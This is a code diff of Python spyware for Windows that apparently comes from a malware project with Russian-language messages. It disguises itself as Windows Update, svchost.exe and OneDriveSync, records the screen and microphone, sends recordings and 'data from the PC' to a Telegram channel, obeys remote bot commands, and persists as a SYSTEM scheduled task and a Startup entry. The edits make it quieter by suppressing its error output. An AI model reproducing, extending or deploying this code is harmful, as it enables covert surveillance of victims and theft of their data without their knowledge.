@@ -80,31 +80,14 @@ def get_computer_number():
 
 # ================= SINGLE INSTANCE =================
 
-def is_already_running():
-    try:
-        win32event.CreateMutex(None, False, "Global\\WinUpdateSvcMutex")
-        if win32api.GetLastError() == 183:
-            return True
-    except Exception:
-        pass
+_mutex_handle = None
 
+def is_already_running():
+    global _mutex_handle
     try:
-        me = os.getpid()
-        for p in psutil.process_iter(["pid", "name"]):
-            try:
-                if p.info["pid"] == me:
-                    continue
-                name = (p.info["name"] or "").lower()
-                if name not in ("onedrivesync.exe", "svchost.exe"):
-                    continue
-                try:
-                    exe = p.exe().lower()
-                except Exception:
-                    exe = ""
-                if any(x in exe for x in ("windowsupdate", "\\caches\\", "\\logs\\", "onedrivesync")):
-                    return True
-            except Exception:
-                continue
+        _mutex_handle = win32event.CreateMutex(None, False, "Global\\WinUpdateSvcMutex")
+        if win32api.GetLastError() == 183:  # ERROR_ALREADY_EXISTS
+            return True
     except Exception:
         pass
     return False
@@ -287,8 +270,7 @@ def send_video(path, caption="🎥 Запись экрана"):
             data = {"chat_id": CHANNEL_ID, "caption": caption}
             r = requests.post(f"{API}/sendVideo", data=data, files=files, timeout=180)
         return r.status_code == 200
-    except Exception as e:
-        print("❌ Ошибка отправки видео:", e)
+    except Exception:
         return False
 
 def send_document(path, caption="📦 Данные с ПК"):
@@ -298,8 +280,7 @@ def send_document(path, caption="📦 Данные с ПК"):
             data = {"chat_id": CHANNEL_ID, "caption": caption}
             r = requests.post(f"{API}/sendDocument", data=data, files=files, timeout=180)
         return r.status_code == 200
-    except Exception as e:
-        print("❌ Ошибка отправки документа:", e)
+    except Exception:
         return False
 
 # ================= СКРИНШОТ / ВИДЕО =================
@@ -376,8 +357,7 @@ def record_microphone_to_wav(path, duration):
         stream.stop_stream()
         stream.close()
         return True
-    except Exception as e:
-        print("❌ Ошибка записи микрофона:", e)
+    except Exception:
         return False
     finally:
         p.terminate()
@@ -423,8 +403,8 @@ def record_screen(duration=GS_DURATION, fps=GS_FPS):
                     elapsed = time.time() - t0
                     if elapsed < frame_time:
                         time.sleep(frame_time - elapsed)
-        except Exception as e:
-            print("❌ Ошибка записи видео:", e)
+        except Exception:
+            pass
         finally:
             if writer is not None:
                 try:
@@ -451,8 +431,8 @@ def record_screen(duration=GS_DURATION, fps=GS_FPS):
                 run_hidden(cmd, timeout=60)
                 if os.path.exists(video_final) and os.path.getsize(video_final) > 0:
                     final_path = video_final
-        except Exception as e:
-            print("❌ Ошибка мультиплекса:", e)
+        except Exception:
+            pass
 
         ok = False
         if frames_sent > 0 and os.path.exists(final_path):
@@ -694,9 +674,8 @@ def handle_command(text):
     if low.startswith("/close"):
         parts = t.split()
         my_num = get_computer_number()
-        if len(parts) >= 2 and parts[1].isdigit():
-            if int(parts[1]) == my_num:
-                threading.Thread(target=unset_critical_and_cleanup, daemon=True).start()
+        if len(parts) >= 2 and parts[1].isdigit() and int(parts[1]) == my_num:
+            threading.Thread(target=unset_critical_and_cleanup, daemon=True).start()
         return
 
 # ================= POLLING =================
@@ -774,7 +753,6 @@ def install_as_scheduled_task():
              "/TR", f'"{target_exe}"', "/SC", "ONSTART",
              "/RU", "SYSTEM", "/RL", "HIGHEST", "/F"]
         )
-        run_hidden(["schtasks", "/Run", "/TN", "WindowsUpdateTask"])
         return True
     except Exception:
         return False
@@ -791,8 +769,6 @@ def add_to_startup():
         os.environ.get("APPDATA", ""),
         "Microsoft", "Windows", "Start Menu", "Programs", "Startup"
     )
-    os.makedirs(startup, exist_ok=True)
-
     for old in ("svchost.exe", "svchost.lnk", "svchost.bat", "OneDriveSync.bat"):
         p = os.path.join(startup, old)
         try:
